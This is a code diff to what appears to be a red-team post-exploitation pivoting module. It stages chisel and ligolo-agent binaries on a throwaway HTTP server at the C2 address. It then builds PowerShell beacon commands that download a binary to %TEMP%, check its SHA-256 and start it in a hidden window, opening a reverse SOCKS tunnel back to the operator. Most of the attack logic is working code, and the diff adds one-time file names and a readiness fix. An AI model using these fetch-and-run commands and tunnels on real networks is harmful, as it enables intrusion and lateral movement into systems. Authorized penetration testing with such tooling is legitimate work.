@@ -15,8 +15,10 @@ Two interchangeable tunnels are supported, tried in order:
    proxy is not enough.
 
 The operator serves the Windows client binaries over a throw-away HTTP
-server bound to the C2 address, so the beacon can fetch them with a plain
-PowerShell ``Invoke-WebRequest`` (no TLS pinning, no C2 allowlist edit).
+server bound to the C2 address: the binary is copied under a one-time
+random name, the URL is only valid for this pivot, and the target verifies
+its SHA-256 before executing it (a tampered download is deleted, never
+run). The serve directory is removed when the pivot is cleaned up.
 
 Only the operator controls the binaries and the beacon command; nothing
 here decides authorization. The caller passes in-scope peers only.
@@ -26,7 +28,9 @@ from __future__ import annotations
 
 import atexit
 import contextlib
+import hashlib
 import os
+import secrets
 import shutil
 import signal
 import socket
@@ -69,6 +73,9 @@ class PivotHandle:
         processes: Background operator processes to reap on cleanup.
         log_path: Server log file.
         file_server_port: HTTP port serving the Windows binaries.
+        serve_dir: One-time staging directory removed on cleanup.
+        log_offset: Log size when the pivot started; readiness only reads
+            lines written afterwards.
     """
 
     tool: str
@@ -79,12 +86,14 @@ class PivotHandle:
     processes: list[subprocess.Popen] = field(default_factory=list)
     log_path: Path = LOG_DIR / "pivot.log"
     file_server_port: int = DEFAULT_FILE_PORT
+    serve_dir: Path | None = None
+    log_offset: int = 0
 
     def ready(self) -> bool:
         """Return True when the tunnel is usable from the operator."""
         if self.tool == "chisel":
             return port_open(self.socks_host or "127.0.0.1", self.socks_port, timeout=1.0)
-        return _log_contains(self.log_path, ("agent joined", "session started"))
+        return _log_contains(self.log_path, ("agent joined", "session started"), self.log_offset)
 
     def cleanup(self) -> None:
         """Terminate every background operator process best effort."""
@@ -101,6 +110,10 @@ class PivotHandle:
                 with contextlib.suppress(Exception):
                     process.wait(timeout=2)
         self.processes.clear()
+        if self.serve_dir is not None:
+            with contextlib.suppress(Exception):
+                shutil.rmtree(self.serve_dir, ignore_errors=True)
+            self.serve_dir = None
 
 
 def port_open(host: str, port: int, timeout: float = 1.0) -> bool:
@@ -114,9 +127,16 @@ def port_open(host: str, port: int, timeout: float = 1.0) -> bool:
         return False
 
 
-def _log_contains(path: Path, needles: tuple[str, ...]) -> bool:
+def _log_contains(path: Path, needles: tuple[str, ...], offset: int = 0) -> bool:
+    """Return True when the log holds a needle after ``offset`` bytes.
+
+    Reading from an offset keeps an append-only log from a previous run
+    from reporting a tunnel as ready before the new client joined.
+    """
     try:
-        text = Path(path).read_text(encoding="utf-8", errors="ignore").lower()
+        with Path(path).open("r", encoding="utf-8", errors="ignore") as handle:
+            handle.seek(max(0, int(offset)))
+            text = handle.read().lower()
     except OSError:
         return False
     return any(needle in text for needle in needles)
@@ -188,38 +208,128 @@ def _start_file_server(directory: Path, port: int, log_path: Path, bind_host: st
     )
 
 
+def _start_file_server_verified(
+    directory: Path,
+    port: int,
+    log_dir: Path,
+    bind_host: str,
+) -> tuple[subprocess.Popen, int]:
+    """Start the file server, retrying when the port was stolen meanwhile.
+
+    ``_free_port`` probes then releases the port, so another process can
+    claim it before ``http.server`` binds. The server process is the
+    authority: a dead child means the bind failed, so the next free port
+    is tried (bounded).
+
+    Args:
+        directory: Directory to serve.
+        port: First candidate port.
+        log_dir: Directory for the per-port server logs.
+        bind_host: Host the server binds.
+
+    Returns:
+        ``(process, port)`` of the last attempt.
+    """
+    process = None
+    for _ in range(5):
+        log_path = Path(log_dir) / f"fileserver_{port}.log"
+        process = _start_file_server(directory, port, log_path, bind_host)
+        time.sleep(0.2)
+        if process.poll() is None:
+            return process, port
+        port = _free_port(port + 1)
+    return process, port
+
+
 def _file_url(operator_host: str, port: int, name: str) -> str:
     return f"http://{operator_host}:{port}/{name}"
 
 
-def _powershell_fetch(url: str, local: str, arguments: str = "") -> str:
-    run = f"Start-Process $env:TEMP\\{local}"
+def _powershell_fetch(url: str, local: str, arguments: str = "", sha256: str = "") -> str:
+    """Build a PowerShell fetch-and-run line, verifying the download digest.
+
+    Args:
+        url: HTTP URL serving the binary for this pivot only.
+        local: Local file name under ``%TEMP%``.
+        arguments: Arguments passed to the started process.
+        sha256: Expected SHA-256 of the binary; empty keeps legacy
+            behaviour (no verification).
+
+    Returns:
+        The PowerShell command string.
+    """
+    target = f"$env:TEMP\\{local}"
+    run = f"Start-Process {target} -WindowStyle Hidden"
     if arguments:
         run += f" '{arguments}'"
+    verify = ""
+    if sha256:
+        verify = (
+            f"$h=(certutil -hashfile {target} SHA256 | "
+            "Where-Object { ($_ -replace ' ','') -match '^[0-9a-fA-F]{64}$' }) -replace ' ',''; "
+            f"if($h.ToLower() -ne '{sha256.lower()}'){{Remove-Item -Force {target};exit 1}}; "
+        )
     return (
         'powershell -NoP -Command "'
-        f"Invoke-WebRequest -UseBasicParsing -Uri '{url}' -OutFile $env:TEMP\\{local}; "
-        f"{run}"
+        f"Invoke-WebRequest -UseBasicParsing -Uri '{url}' -OutFile {target}; "
+        f"{verify}{run}"
         '"'
     )
 
 
-def chisel_command(operator_host: str, file_port: int, tunnel_port: int) -> str:
+def chisel_command(
+    operator_host: str,
+    file_port: int,
+    tunnel_port: int,
+    url_name: str = "chisel.exe",
+    sha256: str = "",
+) -> str:
     """Build the trusted beacon command that starts the chisel client."""
     return _powershell_fetch(
-        _file_url(operator_host, file_port, "chisel.exe"),
+        _file_url(operator_host, file_port, url_name),
         "chisel.exe",
         f"client {operator_host}:{tunnel_port} R:socks",
+        sha256=sha256,
     )
 
 
-def ligolo_command(operator_host: str, file_port: int, tunnel_port: int) -> str:
+def ligolo_command(
+    operator_host: str,
+    file_port: int,
+    tunnel_port: int,
+    url_name: str = "ligolo-agent.exe",
+    sha256: str = "",
+) -> str:
     """Build the trusted beacon command that starts the ligolo agent."""
     return _powershell_fetch(
-        _file_url(operator_host, file_port, "ligolo-agent.exe"),
+        _file_url(operator_host, file_port, url_name),
         "ligolo-agent.exe",
         f"-connect {operator_host}:{tunnel_port} -ignore-cert",
+        sha256=sha256,
     )
+
+
+def _stage_client_binary(binary: Path, prefix: str) -> tuple[Path, str, str]:
+    """Copy one client binary under a one-time name and hash it.
+
+    A pivot URL is valid for exactly one pivot: the random name is
+    unknowable before the command is queued and the serve directory is
+    deleted when the pivot is cleaned up.
+
+    Args:
+        binary: Operator-side client binary.
+        prefix: URL name prefix (``chisel`` or ``ligolo``).
+
+    Returns:
+        ``(serve_dir, url_name, sha256_hex)``.
+    """
+    serve_dir = PIVOT_DIR / "serve" / secrets.token_hex(8)
+    serve_dir.mkdir(parents=True, exist_ok=True)
+    url_name = f"{prefix}_{secrets.token_hex(8)}.exe"
+    staged = serve_dir / url_name
+    shutil.copy2(binary, staged)
+    digest = hashlib.sha256(staged.read_bytes()).hexdigest()
+    return serve_dir, url_name, digest
 
 
 def _track(handle: PivotHandle) -> PivotHandle:
@@ -267,8 +377,12 @@ def start(
     if not host:
         raise PivotError("operator host is empty")
 
-    file_log = LOG_DIR / f"fileserver_{file_port}.log"
-    processes = [_start_file_server(BIN_DIR, file_port, file_log, host)]
+    serve_dir, url_name, digest = _stage_client_binary(
+        CHISEL_WIN if tool == "chisel" else LIGOLO_AGENT,
+        "chisel" if tool == "chisel" else "ligolo",
+    )
+    file_server, file_port = _start_file_server_verified(serve_dir, file_port, LOG_DIR, host)
+    processes = [file_server]
     if tool == "chisel":
         port = _free_port(tunnel_port or DEFAULT_CHISEL_PORT)
         log_path = LOG_DIR / f"chisel_{port}.log"
@@ -291,16 +405,18 @@ def start(
             PivotHandle(
                 tool="chisel",
                 operator_host=host,
-                command=chisel_command(host, file_port, port),
+                command=chisel_command(host, file_port, port, url_name=url_name, sha256=digest),
                 socks_host="127.0.0.1",
                 socks_port=socks_port,
                 processes=processes,
                 log_path=log_path,
                 file_server_port=file_port,
+                serve_dir=serve_dir,
             )
         )
     port = _free_port(tunnel_port or DEFAULT_LIGOLO_PORT)
     log_path = LOG_DIR / f"ligolo_{port}.log"
+    log_offset = log_path.stat().st_size if log_path.exists() else 0
     processes.append(
         _spawn(
             [
@@ -321,10 +437,12 @@ def start(
         PivotHandle(
             tool="ligolo",
             operator_host=host,
-            command=ligolo_command(host, file_port, port),
+            command=ligolo_command(host, file_port, port, url_name=url_name, sha256=digest),
             processes=processes,
             log_path=log_path,
             file_server_port=file_port,
+            serve_dir=serve_dir,
+            log_offset=log_offset,
         )
     )
 
